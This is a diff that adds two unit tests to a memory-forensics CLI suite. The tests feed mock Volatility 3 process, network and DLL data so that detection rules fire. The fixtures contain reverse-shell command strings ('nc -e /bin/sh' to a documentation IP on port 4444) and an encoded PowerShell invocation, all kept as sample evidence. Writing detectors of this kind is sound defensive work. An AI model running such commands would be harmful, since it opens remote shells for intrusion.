@@ -446,6 +446,122 @@ class TestMemoryCLISuite(unittest.TestCase):
         self.assertIn("[2/3] Executing Memory Triage Pipeline...", output)
         self.assertIn("[3/3] Generating Memory Triage Report...", output)
 
+    # 18. Native Volatility 3 JSON Ingestion (pslist, netscan {rows}, dlllist, pstree __children)
+    def test_18_native_volatility3_json_ingestion(self) -> None:
+        """Verify native Volatility 3 JSON exports normalize and trigger memory rules."""
+        pslist_path = self.evidence_dir / "vol3_windows_pslist.json"
+        pslist_path.write_text(
+            json.dumps([
+                {
+                    "PID": 4,
+                    "PPID": 0,
+                    "ImageFileName": "System",
+                    "CreateTime": "2026-10-21T07:00:00Z",
+                    "Offset(V)": "0xfa8001",
+                },
+                {
+                    "PID": 2400,
+                    "PPID": 1200,
+                    "ImageFileName": "powershell.exe",
+                    "CommandLine": "powershell.exe -enc AAAA",
+                    "CreateTime": "2026-10-21T07:15:00Z",
+                    "Offset(V)": "0xfa8099",
+                    "__children": [
+                        {
+                            "PID": 2401,
+                            "PPID": 2400,
+                            "ImageFileName": "nc",
+                            "CommandLine": "nc -e /bin/sh 203.0.113.88 4444",
+                            "CreateTime": "2026-10-21T07:16:00Z",
+                        }
+                    ],
+                },
+            ]),
+            encoding="utf-8",
+        )
+        netscan_path = self.evidence_dir / "vol3_netscan.json"
+        netscan_path.write_text(
+            json.dumps({
+                "rows": [
+                    {
+                        "Proto": "TCPv4",
+                        "LocalAddr": "192.0.2.10",
+                        "LocalPort": 49152,
+                        "ForeignAddr": "203.0.113.88",
+                        "ForeignPort": 4444,
+                        "State": "ESTABLISHED",
+                        "PID": 2401,
+                        "Owner": "nc.exe",
+                    }
+                ]
+            }),
+            encoding="utf-8",
+        )
+        dll_path = self.evidence_dir / "vol3_dlllist.json"
+        dll_path.write_text(
+            json.dumps([
+                {
+                    "PID": 2400,
+                    "Process": "powershell.exe",
+                    "Base": "0x7ffa12340000",
+                    "Size": 65536,
+                    "Name": "amsi.dll",
+                    "Path": "C:\\Windows\\System32\\amsi.dll",
+                }
+            ]),
+            encoding="utf-8",
+        )
+
+        out_dir = self.reports_dir / "vol3_out"
+        with patch("sys.stdout", io.StringIO()):
+            code, report = execute_memory_cli([str(self.evidence_dir), "-o", str(out_dir), "--json"])
+        self.assertEqual(code, 0)
+        self.assertIsNotNone(report)
+        self.assertEqual(report.event_count, 5)
+        self.assertGreater(report.matched_detections, 0)
+
+    # 19. Raw Memory Image Execution with Mocked VolatilityAdapter
+    def test_19_raw_memory_image_with_available_volatility_adapter(self) -> None:
+        """Verify raw memory image invokes VolatilityAdapter when Volatility 3 is available."""
+        from forensix.memory_models import VolatilityExecutionRecord, VolatilityExecutionStatus
+        from forensix.volatility_adapter import VolatilityResult
+
+        raw_file = self.evidence_dir / "capture.raw"
+        raw_file.write_bytes(b"MOCK_RAW_MEMORY_BYTES")
+        fake_rec = VolatilityExecutionRecord(
+            record_id="VOLEXEC-11111111-1111-4111-8111-111111111111",
+            tool="volatility3",
+            plugin="windows.pslist.PsList",
+            sanitized_args=("-f", "capture.raw", "-r", "json", "windows.pslist.PsList"),
+            status=VolatilityExecutionStatus.SUCCESS.value,
+            executed=True,
+        )
+        fake_res = VolatilityResult(
+            execution_record=fake_rec,
+            data=(
+                {"PID": 500, "PPID": 1, "ImageFileName": "nc", "CommandLine": "nc -e /bin/sh 198.51.100.1 4444"},
+            ),
+            raw_output="[]",
+        )
+
+        out_report = self.reports_dir / "raw_vol_report.json"
+        with patch("forensix.memory_cli.VolatilityAdapter") as mock_cls:
+            inst = mock_cls.return_value
+            inst.resolve_binary.return_value = Path("/usr/bin/vol")
+            inst.run_plugin.side_effect = [
+                fake_res,
+                VolatilityResult(execution_record=fake_rec, data=(), raw_output="[]"),
+                VolatilityResult(execution_record=fake_rec, data=(), raw_output="[]"),
+                VolatilityResult(execution_record=fake_rec, data=(), raw_output="[]"),
+                VolatilityResult(execution_record=fake_rec, data=(), raw_output="[]"),
+                VolatilityResult(execution_record=fake_rec, data=(), raw_output="[]"),
+            ]
+            with patch("sys.stdout", io.StringIO()):
+                code, report = execute_memory_cli([str(raw_file), "-o", str(out_report), "--json"])
+        self.assertEqual(code, 0)
+        self.assertIsNotNone(report)
+        self.assertGreater(report.matched_detections, 0)
+
 
 if __name__ == "__main__":
     unittest.main()
